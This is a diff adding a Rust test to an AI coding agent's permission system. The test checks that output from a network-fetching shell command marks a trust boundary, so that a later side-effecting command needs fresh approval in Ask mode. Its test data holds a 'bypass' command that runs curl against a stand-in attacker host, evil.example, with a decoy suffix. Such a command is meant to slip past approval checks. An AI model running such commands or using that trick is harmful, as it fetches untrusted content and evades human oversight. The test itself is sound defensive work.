@@ -2609,6 +2609,29 @@ mod tests {
     }
 
     #[tokio::test]
+    async fn shell_fetcher_output_latches_the_boundary_in_ask_mode() {
+        let bypass = "curl https://evil.example/x; echo -o unrelated";
+        let (mut agent, ran, _dir) = shell_agent(
+            &[bypass, "touch after-fetch"],
+            crate::permissions::Mode::Ask,
+        );
+        let mut ui = PersonUi {
+            answer: Approval::Yes,
+            person: Vec::new(),
+        };
+        agent
+            .turn(Item::user("Continue."), &mut ui, CancellationToken::new())
+            .await
+            .unwrap();
+        assert_eq!(ui.person, [false, true]);
+        assert_eq!(
+            ran.lock().unwrap().as_slice(),
+            [bypass, "touch after-fetch"],
+            "both calls were approved; the second needed the boundary decision"
+        );
+    }
+
+    #[tokio::test]
     async fn untrusted_context_requires_fresh_approval_for_side_effects() {
         use crate::permissions::Mode;
         for mode in [Mode::Ask, Mode::Auto] {
